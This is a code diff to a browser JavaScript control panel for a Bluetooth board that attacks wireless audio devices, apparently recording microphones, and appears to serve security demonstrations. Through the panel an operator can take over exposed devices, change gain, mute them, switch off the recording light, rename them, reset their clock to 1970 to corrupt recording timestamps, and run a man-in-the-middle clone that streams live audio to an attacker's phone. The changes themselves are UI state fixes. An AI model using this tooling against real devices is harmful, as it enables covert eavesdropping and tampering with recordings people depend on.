@@ -21,6 +21,9 @@ let mitmFwd = 0;                  // audio frames relayed through the clone to t
 let pendingAddr = null, pendingKind = "", pendTimer = 0;   // take over / MITM in flight, before the board confirms
 let heldInfo = null;              // {gain,dim,mute,m15,charging,batt,codec,name}: what the held device actually exposes
 let savedGain = 6;               // remember gain before a hardware mute (gain=0) so unmute restores it
+let optGain = null;              // optimistic mic-gain while a change is in flight, so rapid -/+ taps step from the pending value, not a stale read-back
+let buzzPending = false;          // a buzz toggle is in flight; ignore further taps until it settles
+let renameDraft = null;           // preserve a half-typed new name across re-renders (reset on target change)
 let armed = false;                // attack controls are locked until the operator ticks the authorisation box
 const STALE_MS = 20000;           // drop a device from the live list if unheard this long
 
@@ -52,10 +55,10 @@ function tstr(epoch){ return epoch ? new Date(epoch*1000).toLocaleTimeString() :
 // (cmd 0x06 + u32 LE epoch); from then on every detection carries a real wall time,
 // which is what makes the log useful for correlating when a device was encountered.
 function setBoardClock(){
-  if(!cmdChar) return;
+  if(!cmdChar) return Promise.resolve();
   const e = Math.floor(Date.now()/1000);
   const cmd = new Uint8Array([0x06, e & 0xff, (e>>8) & 0xff, (e>>16) & 0xff, (e>>24) & 0xff]);
-  cmdChar.writeValue(cmd)
+  return cmdChar.writeValue(cmd)
     .then(()=>log("board clock set to "+new Date(e*1000).toLocaleString()))
     .catch(err=>log("clock set failed: "+err));
 }
@@ -130,14 +133,21 @@ function buildActions(c, d, s){
           () => { sendCtrl(d.addr, 0x11, [off?0x64:0x00], off?"Turn recording light on":"Turn recording light off"); reread(); });
       }
       if (I.gain >= 0) {
-        act("btn", "Gain -", () => { const g=Math.max(0,(I.gain||0)-1); sendCtrl(d.addr,0x12,[g],"Set mic gain "+g); reread(); });
-        act("btn", "Gain +", () => { const g=Math.min(8,(I.gain||0)+1); sendCtrl(d.addr,0x12,[g],"Set mic gain "+g); reread(); });
+        const base = () => (optGain != null ? optGain : (I.gain || 0));
+        act("btn", "Gain -", () => { const g=Math.max(0,base()-1); optGain=g; sendCtrl(d.addr,0x12,[g],"Set mic gain "+g); reread(); });
+        act("btn", "Gain +", () => { const g=Math.min(8,base()+1); optGain=g; sendCtrl(d.addr,0x12,[g],"Set mic gain "+g); reread(); });
       }
       act("btn", "Clock: set to now", () => sendCtrl(d.addr, 0x31, epochLE(), "Set clock to now"));
       act("btn", "Clock: wreck it (1970)", () => sendCtrl(d.addr, 0x31, epochLE(0), "Tamper clock to 1970, bogus recording timestamps"));
       if (I.m15) {   // devName (rename) only exists alongside 0x15; on older firmware 0x14 is mute, so never write it
-        const inp = document.createElement("input"); inp.className="txt"; inp.placeholder="new name"; inp.value=I.name||""; inp.style.cssText="width:120px"; a.appendChild(inp);
-        mkBtn("btn", "Rename", () => { const nm=(inp.value||"").slice(0,24); if(!nm) return; sendCtrl(d.addr,0x14,[...new TextEncoder().encode(nm)],"Rename to '"+nm+"'"); reread(); });
+        const grp = document.createElement("div"); grp.className = "sy-rename";
+        const inp = document.createElement("input"); inp.className="txt"; inp.placeholder="new name";
+        inp.value = (renameDraft != null ? renameDraft : (I.name || ""));
+        inp.oninput = () => { renameDraft = inp.value; };   // survive the rebuild an INFO update triggers
+        grp.appendChild(inp);
+        const rb = document.createElement("button"); rb.className="btn"; rb.textContent="Rename";
+        rb.onclick = (ev) => { const nm=(inp.value||"").slice(0,24); if(!nm) return; sendCtrl(d.addr,0x14,[...new TextEncoder().encode(nm)],"Rename to '"+nm+"'"); renameDraft=null; reread(); flash(ev.currentTarget); };
+        grp.appendChild(rb); a.appendChild(grp);
       } else note("rename: not on this firmware");
       act("btn", "Re-read levels", () => readSettings());
     } else { note("held off-air. Control writes need this model's characteristics mapped."); }
@@ -157,7 +167,11 @@ function render(){
   // never re-sort by RSSI, so cards do not shuffle under the cursor. Only new cards
   // are appended; the held card floats to the top once when it becomes held.
   const now = Date.now();
-  for(const [addr, d] of devs) { if (now - (d.lastSeen || 0) > STALE_MS && addrKey(addr) !== targetMac) devs.delete(addr); }
+  // While a target is held/pending the board is off-air scanning, so nothing refreshes
+  // the other devices: keep them (dimmed) rather than pruning them away and popping them
+  // back on release. Prune only while genuinely scanning.
+  const canPrune = !targetMac && !pendingAddr;
+  if (canPrune) for(const [addr, d] of devs) { if (now - (d.lastSeen || 0) > STALE_MS) devs.delete(addr); }
   const all = [...devs.values()];
   $("sy-count").textContent = all.length;
   $("sy-nearest").textContent = all.length ? Math.max(...all.map(d => d.rssi)) : "—";
@@ -183,7 +197,7 @@ function render(){
     c.el.className = "dev" + (isTarget ? " held" : "") + (otherBusy ? " unavailable" : "");
     const r = c.refs;
     r.name.textContent = d.dev;
-    r.badge.textContent = isTarget ? (isMitm ? (mitmVictim ? "MITM: RELAYING" : "MITM: ARMED") : "YOU HAVE CONTROL") : "";
+    r.badge.textContent = isTarget ? (isMitm ? (mitmVictim ? (mitmFwd > 0 ? "MITM: RELAYING" : "MITM: VICTIM CONNECTED") : "MITM: ARMED") : "YOU HAVE CONTROL") : "";
     r.badge.style.display = isTarget ? "" : "none";
     // plain-language scope for the audience (raw string stays in the log)
     const scopeLabel = inScope ? "EXPOSED (open)" : d.scope && d.scope.includes("bonded") ? "PROTECTED (encrypted)" : d.scope && d.scope.includes("not on BLE") ? "not a BLE audio link" : "scope unknown";
@@ -197,8 +211,9 @@ function render(){
     r.caps.innerHTML = "<strong>What this exposes:</strong> " + esc(caps.summary) + fw;
     if (isMitm) {
       r.mitm.style.display = "";
-      r.mitm.textContent = mitmVictim ? ("✓ LIVE AUDIO now streaming to the attacker's phone (" + mitmFwd + " frames)") : "cloned and on air; waiting for a victim app to connect to the clone…";
-      r.mitm.style.color = mitmVictim ? "#0a7d2c" : "#b00020";
+      if (!mitmVictim) { r.mitm.textContent = "cloned and on air; waiting for a victim app to connect to the clone…"; r.mitm.style.color = "#b00020"; }
+      else if (mitmFwd > 0) { r.mitm.textContent = "✓ LIVE AUDIO now streaming to the attacker's phone (" + mitmFwd + " frames)"; r.mitm.style.color = "#0a7d2c"; }
+      else { r.mitm.textContent = "victim app connected to the clone; waiting for the first audio frame…"; r.mitm.style.color = "#b36b00"; }
     } else { r.mitm.style.display = "none"; }
     // Live levels read back from the held device (what it actually exposes).
     if (isTarget && !isMitm && heldInfo) {
@@ -301,12 +316,14 @@ function sendCtrl(addrStr, sel, value, label){
 // optimistic here but reconciled authoritatively from the status channel (r.buzz).
 function toggleBuzz(addrStr){
   if(!cmdChar){ log("not connected to a sentry board"); return; }
+  if(buzzPending){ return; }   // a toggle is already in flight; a double-tap must not send two "on"s
   const a = parseAddr(addrStr); if(!a){ log("cannot parse address"); return; }
   const want = !buzzLatched;
+  buzzPending = true;
   const cmd = new Uint8Array([0x01, a.type, ...a.le, want ? 1 : 2]);
   cmdChar.writeValue(cmd)
-    .then(()=>{ buzzLatched = want; log(want?"buzz latched on: sent to board":"buzz off: sent to board"); render(); })
-    .catch(e=>{ log("cmd error: "+e); render(); });
+    .then(()=>{ buzzLatched = want; log(want?"buzz latched on: sent to board":"buzz off: sent to board"); buzzPending = false; render(); })
+    .catch(e=>{ log("cmd error: "+e); buzzPending = false; render(); });
 }
 // Ask the board to read the held device's settings and report them over INFO.
 function readSettings(){ if(cmdChar) cmdChar.writeValue(new Uint8Array([0x08])).catch(e=>log("cmd error: "+e)); }
@@ -315,7 +332,9 @@ function onInfo(ev){
   ingestInfo(r);
 }
 function ingestInfo(r){
+  if (!targetMac) return;   // levels only make sense for a held target; drop a late reply after release
   heldInfo = r;
+  optGain = null;           // real gain has arrived; stop stepping from the optimistic value
   if (r.gain > 0) savedGain = r.gain;
   log("levels: gain="+r.gain+" LED="+r.dim+" mute="+(r.m15?r.mute:(r.gain===0?1:0))+" batt="+r.batt+"% codec="+r.codec+(r.m15&&r.name?(" name='"+r.name+"'"):""));
   render();
@@ -323,6 +342,7 @@ function ingestInfo(r){
 function release(){
   if(!cmdChar){ log("not connected"); return; }
   buzzLatched = false; micMuted = false; ledOff = false; heldInfo = null; pendingAddr = null; clearTimeout(pendTimer);
+  optGain = null; buzzPending = false; savedGain = 6; renameDraft = null;   // per-device state: do not carry gain/latch/name to the next target
   cmdChar.writeValue(new Uint8Array([0x04])).then(()=>log("release: sent to board")).catch(e=>log("cmd error: "+e));
   render();   // optimistic: drop the control panel immediately, status confirms
 }
@@ -334,14 +354,18 @@ function ingestStatus(r){
   const held = r.mode && r.mode !== "scan";
   const was = targetMac;
   const wasVictim = mitmVictim;
+  const wasFwd = mitmFwd;
   targetMode = r.mode || "scan";
   targetMac = held ? addrKey(r.target) : null;
   pendingAddr = null; clearTimeout(pendTimer);          // the board has settled; clear any pending op
   buzzLatched = !!r.buzz;                                // authoritative latch state from the board
+  buzzPending = false;                                  // board has spoken; any optimistic buzz toggle is resolved
   mitmVictim = held && r.mode === "mitm" ? !!r.victim : false;
   if (r.fwd !== undefined) mitmFwd = r.fwd;              // only overwrite when present (no flicker to 0)
+  if (targetMac !== was) { optGain = null; savedGain = 6; heldInfo = null; renameDraft = null; }   // new target: do not carry the last one's levels
   if (!held) { buzzLatched = false; mitmVictim = false; mitmFwd = 0; micMuted = false; ledOff = false; heldInfo = null; }
-  if (mitmVictim && !wasVictim) log("✓ MITM success: a victim app connected to the clone");
+  if (mitmVictim && !wasVictim) log("MITM: a victim app connected to the clone (waiting for audio)");
+  if (mitmVictim && mitmFwd > 0 && wasFwd === 0) log("✓ MITM success: live audio is now relaying to the victim app");
   render();   // status drives the card states (held card + dimmed others)
   const nm = heldName();
   $("sy-mode").textContent = held ? ((r.mode === "mitm" ? "MITM on " : "holding ") + (nm || r.target)) : "scanning";
@@ -365,7 +389,8 @@ async function connect(){
     const svc = await server.getPrimaryService(SVC);
     const det = await svc.getCharacteristic(DET);
     cmdChar = await svc.getCharacteristic(CMD);
-    setBoardClock();   // timestamp the board's detection log to this browser's clock
+    // Subscribe to every channel BEFORE writing anything, so no GATT write races
+    // startNotifications and so we catch the status the clock-set triggers below.
     await det.startNotifications();
     det.addEventListener("characteristicvaluechanged", onDetection);
     try {
@@ -381,17 +406,27 @@ async function connect(){
     $("sy-connState").textContent = "connected"; $("sy-connState").className = "pill good";
     $("sy-btnConnect").disabled = true; $("sy-btnDisconnect").disabled = false;
     log("connected to "+(dev.name||"sentry")+"; listening for detections");
+    // Setting the clock makes the board emit a status notification, which lands as our
+    // initial state snapshot: if it is already holding/MITMing a target, the UI shows it
+    // rather than falsely claiming "scanning".
+    await setBoardClock();
   }catch(e){ log("connect error: "+e); }
 }
 function onDisc(){
+  const wasHolding = !!targetMac;   // if we dropped mid-hold, the board may STILL be holding the target
   $("sy-connState").textContent="not connected"; $("sy-connState").className="pill bad";
   $("sy-btnConnect").disabled=false; $("sy-btnDisconnect").disabled=true; cmdChar=null;
-  $("sy-mode").textContent="scanning"; $("sy-mode").className="pill good";
-  targetMac=null; targetMode="scan"; buzzLatched=false; micMuted=false; ledOff=false;
-  pendingAddr=null; clearTimeout(pendTimer); mitmVictim=false; mitmFwd=0;
+  targetMac=null; targetMode="scan"; buzzLatched=false; buzzPending=false; micMuted=false; ledOff=false; optGain=null; savedGain=6; renameDraft=null;
+  pendingAddr=null; clearTimeout(pendTimer); mitmVictim=false; mitmFwd=0; heldInfo=null;
   devs.clear();   // the list is live-from-board; drop it so no stale cards linger across a reconnect
+  if (wasHolding) {
+    $("sy-mode").textContent="board state unknown"; $("sy-mode").className="pill bad";
+    log("sentry disconnected WHILE HOLDING A TARGET. The board may still be holding/buzzing it: reconnect and Release, or power-cycle the board.");
+  } else {
+    $("sy-mode").textContent="scanning"; $("sy-mode").className="pill good";
+    log("sentry disconnected");
+  }
   render();
-  log("sentry disconnected");
 }
 
 // ---- Rehearsal / offline demo mode (?demo=1) ------------------------------
@@ -452,12 +487,24 @@ function startDemo(){
     });
     if(held&&held.mode==="mitm"&&held.victim){ held.fwd += 8 + Math.floor(Math.random()*6); emitStatus(); }
   }
-  tick(); setInterval(tick, 2000);
+  tick(); const demoTimer = setInterval(tick, 2000);
+  $("sy-btnDisconnect").onclick = ()=>{   // real teardown in demo (there is no BLE link to drop)
+    clearInterval(demoTimer); held=null; cmdChar=null; devs.clear(); ingestStatus({mode:"scan",target:"-",clock,buzz:0});
+    $("sy-connState").textContent="not connected"; $("sy-connState").className="pill bad";
+    $("sy-btnConnect").disabled=false; $("sy-btnDisconnect").disabled=true;
+    log("demo stopped. Reload with ?demo=1 to restart.");
+  };
 }
 
 if ($("sy-btnConnect")) {
   $("sy-btnConnect").onclick = connect;
-  $("sy-btnDisconnect").onclick = ()=>{ if(server&&server.connected) server.disconnect(); };
+  $("sy-btnDisconnect").onclick = ()=>{
+    if (cmdChar && targetMac) {   // never drop the link with a target still held/buzzing: release it first
+      log("releasing target before disconnect…");
+      release();
+      setTimeout(()=>{ if(server&&server.connected) server.disconnect(); }, 500);
+    } else if (server && server.connected) { server.disconnect(); }
+  };
   if ($("sy-btnClearLog")) $("sy-btnClearLog").onclick = ()=>{ const c=$("sy-console"); if(c) c.textContent=""; };
   if ($("sy-arm")) $("sy-arm").onchange = (e)=>{ armed = e.target.checked; const w=e.target.closest(".arm"); if(w) w.classList.toggle("on", armed); log(armed?"attack controls ARMED":"attack controls locked"); render(); };
   setInterval(render, 5000);   // prune devices that have gone quiet, keep count/nearest honest
